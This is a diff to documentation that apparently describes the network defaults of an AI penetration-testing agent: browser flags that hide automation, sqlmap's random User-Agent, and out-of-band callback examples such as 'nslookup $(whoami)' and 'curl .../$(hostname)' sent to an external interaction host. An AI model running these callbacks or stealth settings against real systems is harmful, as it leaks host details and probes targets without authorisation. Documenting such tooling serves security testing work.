@@ -838,9 +838,13 @@ with the Caido proxy listening on port 48080 inside it
 ### Network defaults
 
 - Browser User-Agent `Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko)
-  Chrome/131.0.0.0 Safari/537.36`, Chromium started with
-  `--disable-blink-features=AutomationControlled,--no-first-run,--no-default-browser-check,--lang=en-US`
-  ([Dockerfile:124-126](https://github.com/usestrix/strix/blob/6fd105fb8ed968a7c9f1a9e850c720f64f6e8053/containers/Dockerfile#L124-L126)).
+  Chrome/131.0.0.0 Safari/537.36`, Chromium started with these arguments
+  ([Dockerfile:124-126](https://github.com/usestrix/strix/blob/6fd105fb8ed968a7c9f1a9e850c720f64f6e8053/containers/Dockerfile#L124-L126)):
+
+  ```text
+  --disable-blink-features=AutomationControlled,--no-first-run,--no-default-browser-check,--lang=en-US
+  ```
+
 - A request replayed through the proxy with no `User-Agent` gets
   `Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0
   Safari/537.36`, and a `Host` header from the URL
@@ -890,7 +894,7 @@ with the Caido proxy listening on port 48080 inside it
   ([naabu.md:35](https://github.com/usestrix/strix/blob/6fd105fb8ed968a7c9f1a9e850c720f64f6e8053/strix/skills/tooling/naabu.md#L35))
   and `subfinder -all -recursive -rl 20`
   ([subfinder.md:35](https://github.com/usestrix/strix/blob/6fd105fb8ed968a7c9f1a9e850c720f64f6e8053/strix/skills/tooling/subfinder.md#L35)).
-  With `--random-agent`, sqlmap sends a browser User-Agent rather than its own.
+  `sqlmap --random-agent` sends a browser User-Agent rather than its own.
 - Out-of-band callbacks: the skills tell the agent to use `interactsh-client` for a random name
   under `oast[.]fun`, with examples that put the target's user or host name in the label
   (`nslookup $(whoami).xyz.oast[.]fun`, `curl https://xyz.oast[.]fun/$(hostname)`)
